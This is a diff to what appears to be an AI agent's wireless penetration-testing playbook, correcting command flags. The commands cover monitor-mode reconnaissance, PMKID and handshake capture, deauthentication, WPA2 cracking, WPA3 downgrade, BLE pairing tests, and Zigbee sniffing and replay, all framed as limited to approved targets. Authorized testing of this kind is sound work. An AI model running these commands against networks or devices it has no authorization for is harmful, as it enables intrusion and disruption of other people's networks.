@@ -16,11 +16,11 @@ Approved `SSID/BSSID/device` only. Every command via `cyber_process` `argv`. Bou
 ### 1. Wireless reconnaissance
 
 ```
-cyber_process argv=["sudo","airmon-ng","start","wlan0"]
+cyber_process argv=["sudo","-n","airmon-ng","start","wlan0"]
 ```
 
 ```
-cyber_process argv=["sudo","airodump-ng","wlan0mon","--bssid","<TARGET_BSSID>","-c","<CHANNEL>","--output-format","csv","-w","recon"]
+cyber_process argv=["sudo","-n","airodump-ng","wlan0mon","--bssid","<TARGET_BSSID>","-c","<CHANNEL>","--output-format","csv","-w","recon"]
 ```
 
 Record: SSID, BSSID, channel, encryption (WPA2/WPA3/WEP/Open), cipher (CCMP/TKIP), auth (PSK/Enterprise), connected clients. Hash the CSV output. Stop capture after 60 seconds.
@@ -39,7 +39,7 @@ Confirm IP assignment and connectivity. This is the functional baseline.
 ### 3. WPA2-PSK — PMKID capture (no deauth)
 
 ```
-cyber_process argv=["sudo","hcxdumptool","-i","wlan0mon","--filterlist_ap=<bssid-file>","--filtermode=2","--enable_status=1","-o","capture.pcapng"]
+cyber_process argv=["sudo","-n","hcxdumptool","-i","wlan0mon","-w","capture.pcapng","--bpf=<approved-ap-bpf>","-F"]
 ```
 
 Extract hash:
@@ -59,13 +59,13 @@ If cracked → weak PSK candidate. Record the hash, wordlist used, and time to c
 ### 4. WPA2-PSK — 4-way handshake (approved deauth only)
 
 ```
-cyber_process argv=["sudo","airodump-ng","wlan0mon","--bssid","<TARGET_BSSID>","-c","<CHANNEL>","-w","handshake"]
+cyber_process argv=["sudo","-n","airodump-ng","wlan0mon","--bssid","<TARGET_BSSID>","-c","<CHANNEL>","-w","handshake"]
 ```
 
 Approved deauth (test network only, max 3 frames):
 
 ```
-cyber_process argv=["sudo","aireplay-ng","-0","3","-a","<TARGET_BSSID>","-c","<CLIENT_MAC>","wlan0mon"]
+cyber_process argv=["sudo","-n","aireplay-ng","-0","3","-a","<TARGET_BSSID>","-c","<CLIENT_MAC>","wlan0mon"]
 ```
 
 Verify capture:
@@ -79,7 +79,7 @@ cyber_process argv=["aircrack-ng","-w","<wordlist>","handshake-01.cap"]
 Check for SAE transition mode (WPA3+WPA2 mixed):
 
 ```
-cyber_process argv=["sudo","airodump-ng","wlan0mon","--bssid","<TARGET_BSSID>","-c","<CHANNEL>","--output-format","csv","-w","wpa3check"]
+cyber_process argv=["sudo","-n","airodump-ng","wlan0mon","--bssid","<TARGET_BSSID>","-c","<CHANNEL>","--output-format","csv","-w","wpa3check"]
 ```
 
 If the AP advertises both WPA2 and WPA3 RSN IEs → SAE transition mode. Force WPA2 association:
@@ -131,7 +131,7 @@ Pixie Dust offline attack. If PIN recovered → WPS Pixie Dust candidate. If loc
 ### 8. BLE — unauthenticated read
 
 ```
-cyber_process argv=["sudo","hcitool","lescan"]
+cyber_process argv=["sudo","-n","hcitool","lescan"]
 ```
 
 Enumerate services on approved device:
@@ -158,7 +158,7 @@ If pairing succeeds with no PIN/confirmation → Just Works (no MITM protection)
 ### 9. Zigbee — key sniffing and replay
 
 ```
-cyber_process argv=["zbdump","-f","15","-c","zigbee_capture.pcap","-w"]
+cyber_process argv=["zbdump","-f","15","-w","zigbee_capture.pcap"]
 ```
 
 Check for default trust center key:
@@ -170,7 +170,7 @@ cyber_process argv=["zbgoodfind","-f","zigbee_capture.pcap"]
 If `ZigBeeAlliance09` decrypts traffic → default key candidate. Test replay:
 
 ```
-cyber_process argv=["zbreplay","-f","zigbee_capture.pcap","-c","15"]
+cyber_process argv=["zbreplay","-r","zigbee_capture.pcap","-f","15"]
 ```
 
 If replayed frame triggers device action → replay attack candidate.
